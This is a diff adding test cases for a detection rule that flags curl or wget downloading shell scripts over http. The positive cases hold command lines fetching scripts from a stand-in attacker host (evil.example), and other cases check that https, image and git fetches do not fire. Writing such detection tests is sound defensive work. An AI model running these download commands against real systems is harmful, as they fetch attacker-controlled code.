@@ -1,0 +1,22 @@
+rule_id: SIGMA-DOWNLOAD-001
+cases:
+  - name: curl piping a remote shell script fires
+    events:
+      - {event_type: process_start, host: h1, process: {name: curl, cmdline: [curl, 'http://evil.example/x.sh']}}
+    expect: match
+  - name: wget fetching a remote shell script fires
+    events:
+      - {event_type: process_start, host: h1, process: {name: wget, cmdline: [wget, 'http://evil.example/setup.sh']}}
+    expect: match
+  - name: curl over https does not fire (selection_remote requires http://)
+    events:
+      - {event_type: process_start, host: h1, process: {name: curl, cmdline: [curl, 'https://example.com/x.sh']}}
+    expect: no_match
+  - name: curl fetching a non-script file does not fire
+    events:
+      - {event_type: process_start, host: h1, process: {name: curl, cmdline: [curl, 'http://example.com/image.png']}}
+    expect: no_match
+  - name: unrelated tool never fires
+    events:
+      - {event_type: process_start, host: h1, process: {name: git, cmdline: [git, clone, 'http://example.com/repo.sh']}}
+    expect: no_match
